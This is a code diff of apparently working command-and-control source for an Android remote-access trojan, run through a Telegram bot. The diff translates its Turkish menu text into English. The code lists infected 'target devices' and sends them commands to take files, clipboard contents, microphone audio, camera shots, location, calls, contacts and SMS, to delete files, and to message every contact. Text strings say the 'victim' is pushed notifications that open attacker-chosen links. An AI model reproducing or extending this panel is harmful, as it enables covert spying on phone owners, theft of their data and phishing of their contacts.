+                '°• 𝙂𝙧𝙚𝙖𝙩, 𝙣𝙤𝙬 𝙚𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙡𝙞𝙣𝙠 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙗𝙚 𝙤𝙥𝙚𝙣𝙚𝙙 𝙗𝙮 𝙩𝙝𝙚 𝙣𝙤𝙩𝙞𝙛𝙞𝙘𝙖𝙩𝙞𝙤𝙣\n\n' +
+                '• ᴡʜᴇɴ ᴛʜᴇ ᴠɪᴄᴛɪᴍ ᴄʟɪᴄᴋꜱ ᴏɴ ᴛʜᴇ ɴᴏᴛɪꜰɪᴄᴀᴛɪᴏɴ, ᴛʜᴇ ʟɪɴᴋ ʏᴏᴜ ᴀʀᴇ ᴇɴᴛᴇʀɪɴɢ ᴡɪʟʟ ʙᴇ ᴏᴘᴇɴᴇᴅ',
                 {reply_markup: {force_reply: true}}
             )
         }
-        if (message.reply_to_message.text.includes('°• 𝙃𝙖𝙧𝙞𝙠𝙖, ş𝙞𝙢𝙙𝙞 𝙗𝙞𝙡𝙙𝙞𝙧𝙞𝙢𝙞𝙣 𝙖ç𝙖𝙘𝙖ğı 𝙗𝙖ğ𝙡𝙖𝙣𝙩ı𝙮ı 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙂𝙧𝙚𝙖𝙩, 𝙣𝙤𝙬 𝙚𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙡𝙞𝙣𝙠 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙗𝙚 𝙤𝙥𝙚𝙣𝙚𝙙 𝙗𝙮 𝙩𝙝𝙚 𝙣𝙤𝙩𝙞𝙛𝙞𝙘𝙖𝙩𝙞𝙤𝙣')) {
             const link = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -276,18 +276,18 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.reply_to_message.text.includes('°• Ç𝙖𝙡𝙢𝙖𝙠 𝙞𝙨𝙩𝙚𝙙𝙞ğ𝙞𝙣𝙞𝙯 𝙨𝙚𝙨 𝙗𝙖ğ𝙡𝙖𝙣𝙩ı𝙨ı𝙣ı 𝙜𝙞𝙧𝙞𝙣')) {
+        if (message.reply_to_message.text.includes('°• 𝙀𝙣𝙩𝙚𝙧 𝙩𝙝𝙚 𝙖𝙪𝙙𝙞𝙤 𝙡𝙞𝙣𝙠 𝙮𝙤𝙪 𝙬𝙖𝙣𝙩 𝙩𝙤 𝙥𝙡𝙖𝙮')) {
             const audioLink = message.text
             appSocket.clients.forEach(function each(ws) {
                 if (ws.uuid == currentUuid) {
@@ -296,12 +296,12 @@ appBot.on('message', (message) => {
             });
             currentUuid = ''
             appBot.sendMessage(id,
-                '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-                '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+                '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+                '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
@@ -311,44 +311,44 @@ appBot.on('message', (message) => {
     if (id == chatId) {
         if (message.text == '/start') {
             appBot.sendMessage(id,
-                '°• 𝙁𝙞𝙭𝙤 𝙙𝙚𝙫 𝙥𝙖𝙣𝙚𝙡𝙚 𝙝𝙤ş 𝙜𝙚𝙡𝙙𝙞𝙣𝙞𝙯\n\n' +
-                '• ᴜʏɢᴜʟᴀᴍᴀ ʜᴇᴅᴇꜰ ᴄİʜᴀᴢᴅᴀ ʏüᴋʟüʏꜱᴇ ʙᴀğʟᴀɴᴛıʏı ʙᴇᴋʟᴇʏİɴ\n\n' +
-                '• ʙᴀğʟᴀɴᴛı ᴍᴇꜱᴀᴊı ᴀʟᴅıĞıɴıᴢᴅᴀ ʜᴇᴅᴇꜰ ᴄİʜᴀᴢ ʙᴀğʟᴀɴᴍış ᴠᴇ ᴋᴏᴍᴜᴛ ᴀʟᴍᴀʏᴀ ʜᴀᴢıʀ ᴅᴇᴍᴇᴋᴛİʀ\n\n' +
-                '• ᴋᴏᴍᴜᴛ ʙᴜᴛᴏɴᴜɴᴀ ᴛıᴋʟᴀʏıᴘ İꜱᴛᴇᴅİğİɴİᴢ ᴄİʜᴀᴢı ꜱᴇçİɴ ᴠᴇ ᴋᴏᴍᴜᴛʟᴀʀ ᴀʀᴀꜱıɴᴅᴀɴ İꜱᴛᴇᴅİğİɴİᴢ ᴋᴏᴍᴜᴛᴜ ꜱᴇçİɴ\n\n' +
-                '• ʙᴏᴛᴛᴀ ʜᴇʀʜᴀɴɢİ ʙİʀ ʏᴇʀᴅᴇ ᴛᴀᴋıʟıʀꜱᴀɴıᴢ /start ᴋᴏᴍᴜᴛᴜɴᴜ ɢöɴᴅᴇʀİɴ\n\n' +
+                '°• 𝙒𝙚𝙡𝙘𝙤𝙢𝙚 𝙩𝙤 𝙛𝙞𝙭𝙤 𝙙𝙚𝙫 𝙥𝙖𝙣𝙚𝙡\n\n' +
+                '• ɪꜰ ᴛʜᴇ ᴀᴘᴘʟɪᴄᴀᴛɪᴏɴ ɪꜱ ɪɴꜱᴛᴀʟʟᴇᴅ ᴏɴ ᴛʜᴇ ᴛᴀʀɢᴇᴛ ᴅᴇᴠɪᴄᴇ, ᴡᴀɪᴛ ꜰᴏʀ ᴛʜᴇ ᴄᴏɴɴᴇᴄᴛɪᴏɴ\n\n' +
+                '• ᴡʜᴇɴ ʏᴏᴜ ʀᴇᴄᴇɪᴠᴇ ᴛʜᴇ ᴄᴏɴɴᴇᴄᴛɪᴏɴ ᴍᴇꜱꜱᴀɢᴇ, ɪᴛ ᴍᴇᴀɴꜱ ᴛʜᴀᴛ ᴛʜᴇ ᴛᴀʀɢᴇᴛ ᴅᴇᴠɪᴄᴇ ɪꜱ ᴄᴏɴɴᴇᴄᴛᴇᴅ ᴀɴᴅ ʀᴇᴀᴅʏ ᴛᴏ ʀᴇᴄᴇɪᴠᴇ ᴛʜᴇ ᴄᴏᴍᴍᴀɴᴅ\n\n' +
+                '• ᴄʟɪᴄᴋ ᴏɴ ᴛʜᴇ ᴄᴏᴍᴍᴀɴᴅ ʙᴜᴛᴛᴏɴ ᴀɴᴅ ꜱᴇʟᴇᴄᴛ ᴛʜᴇ ᴅᴇꜱɪʀᴇᴅ ᴅᴇᴠɪᴄᴇ ᴛʜᴇɴ ꜱᴇʟᴇᴄᴛ ᴛʜᴇ ᴅᴇꜱɪʀᴇᴅ ᴄᴏᴍᴍᴀɴᴅ ᴀᴍᴏɴɢ ᴛʜᴇ ᴄᴏᴍᴍᴀɴᴅꜱ\n\n' +
+                '• ɪꜰ ʏᴏᴜ ɢᴇᴛ ꜱᴛᴜᴄᴋ ꜱᴏᴍᴇᴡʜᴇʀᴇ ɪɴ ᴛʜᴇ ʙᴏᴛ, ꜱᴇɴᴅ /start ᴄᴏᴍᴍᴀɴᴅ\n\n' +
                 'https://t.me/DARK_DEV_OFC',
                 {
                     parse_mode: "HTML",
                     "reply_markup": {
-                        "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                        "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                         'resize_keyboard': true
                     }
                 }
             )
         }
-        if (message.text == '𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧') {
+        if (message.text == '𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨') {
             if (appClients.size == 0) {
                 appBot.sendMessage(id,
-                    '°• 𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯 𝙗𝙪𝙡𝙪𝙣𝙢𝙪𝙮𝙤𝙧\n\n' +
-                    '• ᴜʏɢᴜʟᴀᴍᴀɴıɴ ʜᴇᴅᴇꜰ ᴄİʜᴀᴢᴅᴀ ʏüᴋʟü ᴏʟᴅᴜğᴜɴᴅᴀɴ ᴇᴍİɴ ᴏʟᴜɴ'
+                    '°• 𝙉𝙤 𝙘𝙤𝙣𝙣𝙚𝙘𝙩𝙞𝙣𝙜 𝙙𝙚𝙫𝙞𝙘𝙚𝙨 𝙖𝙫𝙖𝙞𝙡𝙖𝙗𝙡𝙚\n\n' +
+                    '• ᴍᴀᴋᴇ ꜱᴜʀᴇ ᴛʜᴇ ᴀᴘᴘʟɪᴄᴀᴛɪᴏɴ ɪꜱ ɪɴꜱᴛᴀʟʟᴇᴅ ᴏɴ ᴛʜᴇ ᴛᴀʀɢᴇᴛ ᴅᴇᴠɪᴄᴇ'
                 )
             } else {
-                let text = '°• 𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧ı𝙣 𝙡𝙞𝙨𝙩𝙚𝙨𝙞 :\n\n'
+                let text = '°• 𝙇𝙞𝙨𝙩 𝙤𝙛 𝙘𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨 :\n\n'
                 appClients.forEach(function (value, key, map) {
-                    text += `• ᴄİʜᴀᴢ ᴍᴏᴅᴇʟİ : <b>${value.model}</b>\n` +
-                        `• Şᴀʀᴊ : <b>${value.battery}</b>\n` +
-                        `• ᴀɴᴅʀᴏİᴅ ꜱüʀüᴍü : <b>${value.version}</b>\n` +
-                        `• ᴇᴋʀᴀɴ ᴘᴀʀʟᴀᴋʟıĞı : <b>${value.brightness}</b>\n` +
-                        `• ᴏᴘᴇʀᴀᴛöʀ : <b>${value.provider}</b>\n\n`
+                    text += `• ᴅᴇᴠɪᴄᴇ ᴍᴏᴅᴇʟ : <b>${value.model}</b>\n` +
+                        `• ʙᴀᴛᴛᴇʀʏ : <b>${value.battery}</b>\n` +
+                        `• ᴀɴᴅʀᴏɪᴅ ᴠᴇʀꜱɪᴏɴ : <b>${value.version}</b>\n` +
+                        `• ꜱᴄʀᴇᴇɴ ʙʀɪɢʜᴛɴᴇꜱꜱ : <b>${value.brightness}</b>\n` +
+                        `• ᴘʀᴏᴠɪᴅᴇʀ : <b>${value.provider}</b>\n\n`
                 })
                 appBot.sendMessage(id, text, {parse_mode: "HTML"})
             }
         }
-        if (message.text == '𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧') {
+        if (message.text == '𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙') {
             if (appClients.size == 0) {
                 appBot.sendMessage(id,
-                    '°• 𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯 𝙗𝙪𝙡𝙪𝙣𝙢𝙪𝙮𝙤𝙧\n\n' +
-                    '• ᴜʏɢᴜʟᴀᴍᴀɴıɴ ʜᴇᴅᴇꜰ ᴄİʜᴀᴢᴅᴀ ʏüᴋʟü ᴏʟᴅᴜğᴜɴᴅᴀ ᴇᴍİɴ ᴏʟᴜɴ'
+                    '°• 𝙉𝙤 𝙘𝙤𝙣𝙣𝙚𝙘𝙩𝙞𝙣𝙜 𝙙𝙚𝙫𝙞𝙘𝙚𝙨 𝙖𝙫𝙖𝙞𝙡𝙖𝙗𝙡𝙚\n\n' +
+                    '• ᴍᴀᴋᴇ ꜱᴜʀᴇ ᴛʜᴇ ᴀᴘᴘʟɪᴄᴀᴛɪᴏɴ ɪꜱ ɪɴꜱᴛᴀʟʟᴇᴅ ᴏɴ ᴛʜᴇ ᴛᴀʀɢᴇᴛ ᴅᴇᴠɪᴄᴇ'
                 )
             } else {
                 const deviceListKeyboard = []
@@ -358,7 +358,7 @@ appBot.on('message', (message) => {
                         callback_data: 'device:' + key
                     }])
                 })
-                appBot.sendMessage(id, '°• 𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧𝙢𝙖𝙠 𝙞ç𝙞𝙣 𝙘𝙞𝙝𝙖𝙯 𝙨𝙚ç𝙞𝙣', {
+                appBot.sendMessage(id, '°• 𝙎𝙚𝙡𝙚𝙘𝙩 𝙙𝙚𝙫𝙞𝙘𝙚 𝙩𝙤 𝙚𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙚𝙣𝙙', {
                     "reply_markup": {
                         "inline_keyboard": deviceListKeyboard,
                     },
@@ -366,7 +366,7 @@ appBot.on('message', (message) => {
             }
         }
     } else {
-        appBot.sendMessage(id, '°• 𝙀𝙧𝙞ş𝙞𝙢 𝙧𝙚𝙙𝙙𝙚𝙙𝙞𝙡𝙙𝙞')
+        appBot.sendMessage(id, '°• 𝙋𝙚𝙧𝙢𝙞𝙨𝙨𝙞𝙤𝙣 𝙙𝙚𝙣𝙞𝙚𝙙')
     }
 })
 appBot.on("callback_query", (callbackQuery) => {
@@ -376,51 +376,51 @@ appBot.on("callback_query", (callbackQuery) => {
     const uuid = data.split(':')[1]
     console.log(uuid)
     if (commend == 'device') {
-        appBot.editMessageText(`°• <b>${appClients.get(data.split(':')[1]).model}</b> 𝙘𝙞𝙝𝙖𝙯ı 𝙞ç𝙞𝙣 𝙠𝙤𝙢𝙪𝙩 𝙨𝙚ç𝙞𝙣`, {
+        appBot.editMessageText(`°• 𝙎𝙚𝙡𝙚𝙘𝙩 𝙘𝙤𝙢𝙢𝙖𝙣𝙙 𝙛𝙤𝙧 𝙙𝙚𝙫𝙞𝙘𝙚 : <b>${appClients.get(data.split(':')[1]).model}</b>`, {
             width: 10000,
             chat_id: id,
             message_id: msg.message_id,
             reply_markup: {
                 inline_keyboard: [
                     [
-                        {text: '𝙐𝙮𝙜𝙪𝙡𝙖𝙢𝙖𝙡𝙖𝙧', callback_data: `apps:${uuid}`},
-                        {text: '𝘾𝙞𝙝𝙖𝙯 𝙗𝙞𝙡𝙜𝙞𝙨𝙞', callback_data: `device_info:${uuid}`}
+                        {text: '𝘼𝙥𝙥𝙨', callback_data: `apps:${uuid}`},
+                        {text: '𝘿𝙚𝙫𝙞𝙘𝙚 𝙞𝙣𝙛𝙤', callback_data: `device_info:${uuid}`}
                     ],
                     [
-                        {text: '𝘿𝙤𝙨𝙮𝙖 𝙖𝙡', callback_data: `file:${uuid}`},
-                        {text: '𝘿𝙤𝙨𝙮𝙖 𝙨𝙞𝙡', callback_data: `delete_file:${uuid}`}
+                        {text: '𝙂𝙚𝙩 𝙛𝙞𝙡𝙚', callback_data: `file:${uuid}`},
+                        {text: '𝘿𝙚𝙡𝙚𝙩𝙚 𝙛𝙞𝙡𝙚', callback_data: `delete_file:${uuid}`}
                     ],
                     [
-                        {text: '𝙋𝙖𝙣𝙤', callback_data: `clipboard:${uuid}`},
-                        {text: '𝙈𝙞𝙠𝙧𝙤𝙛𝙤𝙣', callback_data: `microphone:${uuid}`},
+                        {text: '𝘾𝙡𝙞𝙥𝙗𝙤𝙖𝙧𝙙', callback_data: `clipboard:${uuid}`},
+                        {text: '𝙈𝙞𝙘𝙧𝙤𝙥𝙝𝙤𝙣𝙚', callback_data: `microphone:${uuid}`},
                     ],
                     [
-                        {text: '𝘼𝙣𝙖 𝙠𝙖𝙢𝙚𝙧𝙖', callback_data: `camera_main:${uuid}`},
-                        {text: 'Ö𝙣 𝙠𝙖𝙢𝙚𝙧𝙖', callback_data: `camera_selfie:${uuid}`}
+                        {text: '𝙈𝙖𝙞𝙣 𝙘𝙖𝙢𝙚𝙧𝙖', callback_data: `camera_main:${uuid}`},
+                        {text: '𝙎𝙚𝙡𝙛𝙞𝙚 𝙘𝙖𝙢𝙚𝙧𝙖', callback_data: `camera_selfie:${uuid}`}
                     ],
                     [
-                        {text: '𝙆𝙤𝙣𝙪𝙢', callback_data: `location:${uuid}`},
-                        {text: '𝙏𝙤𝙖𝙨𝙩 𝙢𝙚𝙨𝙖𝙟ı', callback_data: `toast:${uuid}`}
+                        {text: '𝙇𝙤𝙘𝙖𝙩𝙞𝙤𝙣', callback_data: `location:${uuid}`},
+                        {text: '𝙏𝙤𝙖𝙨𝙩', callback_data: `toast:${uuid}`}
                     ],
                     [
-                        {text: '𝘼𝙧𝙖𝙢𝙖𝙡𝙖𝙧', callback_data: `calls:${uuid}`},
-                        {text: '𝙆𝙞ş𝙞𝙡𝙚𝙧', callback_data: `contacts:${uuid}`}
+                        {text: '𝘾𝙖𝙡𝙡𝙨', callback_data: `calls:${uuid}`},
+                        {text: '𝘾𝙤𝙣𝙩𝙖𝙘𝙩𝙨', callback_data: `contacts:${uuid}`}
                     ],
                     [
-                        {text: '𝙏𝙞𝙩𝙧𝙚ş𝙞𝙢', callback_data: `vibrate:${uuid}`},
-                        {text: '𝘽𝙞𝙡𝙙𝙞𝙧𝙞𝙢 𝙜ö𝙨𝙩𝙚𝙧', callback_data: `show_notification:${uuid}`}
+                        {text: '𝙑𝙞𝙗𝙧𝙖𝙩𝙚', callback_data: `vibrate:${uuid}`},
+                        {text: '𝙎𝙝𝙤𝙬 𝙣𝙤𝙩𝙞𝙛𝙞𝙘𝙖𝙩𝙞𝙤𝙣', callback_data: `show_notification:${uuid}`}
                     ],
                     [
-                        {text: '𝙈𝙚𝙨𝙖𝙟𝙡𝙖𝙧', callback_data: `messages:${uuid}`},
-                        {text: '𝙈𝙚𝙨𝙖𝙟 𝙜ö𝙣𝙙𝙚𝙧', callback_data: `send_message:${uuid}`}
+                        {text: '𝙈𝙚𝙨𝙨𝙖𝙜𝙚𝙨', callback_data: `messages:${uuid}`},
+                        {text: '𝙎𝙚𝙣𝙙 𝙢𝙚𝙨𝙨𝙖𝙜𝙚', callback_data: `send_message:${uuid}`}
                     ],
                     [
-                        {text: '𝙎𝙚𝙨 ç𝙖𝙡', callback_data: `play_audio:${uuid}`},
-                        {text: '𝙎𝙚𝙨𝙞 𝙙𝙪𝙧𝙙𝙪𝙧', callback_data: `stop_audio:${uuid}`},
+                        {text: '𝙋𝙡𝙖𝙮 𝙖𝙪𝙙𝙞𝙤', callback_data: `play_audio:${uuid}`},
+                        {text: '𝙎𝙩𝙤𝙥 𝙖𝙪𝙙𝙞𝙤', callback_data: `stop_audio:${uuid}`},
                     ],
                     [
                         {
-                            text: '𝙏ü𝙢 𝙠𝙞ş𝙞𝙡𝙚𝙧𝙚 𝙢𝙚𝙨𝙖𝙟 𝙜ö𝙣𝙙𝙚𝙧',
+                            text: '𝙎𝙚𝙣𝙙 𝙢𝙚𝙨𝙨𝙖𝙜𝙚 𝙩𝙤 𝙖𝙡𝙡 𝙘𝙤𝙣𝙩𝙖𝙘𝙩𝙨',
                             callback_data: `send_message_to_all:${uuid}`
                         }
                     ],
@@ -437,12 +437,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -456,12 +456,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -475,12 +475,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -494,12 +494,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -513,12 +513,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
-            '• ʙİʀᴋᴀç ᴀɴ İçİɴᴅᴇ ʏᴀɴıᴛ ᴀʟᴀᴄᴀᴋꜱıɴıᴢ',
+            '°• 𝙔𝙤𝙪𝙧 𝙧𝙚𝙦𝙪𝙚𝙨𝙩 𝙞𝙨 𝙤𝙣 𝙥𝙧𝙤𝙘𝙚𝙨𝙨\n\n' +
+            '• ʏᴏᴜ ᴡɪʟʟ ʀᴇᴄᴇɪᴠᴇ ᴀ ʀᴇꜱᴘᴏɴꜱᴇ ɪɴ ᴛʜᴇ ɴᴇxᴛ ꜰᴇᴡ ᴍᴏᴍᴇɴᴛꜱ',
             {
                 parse_mode: "HTML",
                 "reply_markup": {
-                    "keyboard": [["𝘽𝙖ğ𝙡ı 𝙘𝙞𝙝𝙖𝙯𝙡𝙖𝙧"], ["𝙆𝙤𝙢𝙪𝙩 ç𝙖𝙡ıŞ𝙩ı𝙧"]],
+                    "keyboard": [["𝘾𝙤𝙣𝙣𝙚𝙘𝙩𝙚𝙙 𝙙𝙚𝙫𝙞𝙘𝙚𝙨"], ["𝙀𝙭𝙚𝙘𝙪𝙩𝙚 𝙘𝙤𝙢𝙢𝙖𝙣𝙙"]],
                     'resize_keyboard': true
                 }
             }
@@ -532,12 +532,12 @@ appBot.on("callback_query", (callbackQuery) => {
         });
         appBot.deleteMessage(id, msg.message_id)
         appBot.sendMessage(id,
-            '°• İ𝙨𝙩𝙚ğ𝙞𝙣𝙞𝙯 𝙞ş𝙡𝙚𝙣𝙞𝙮𝙤𝙧\n\n' +
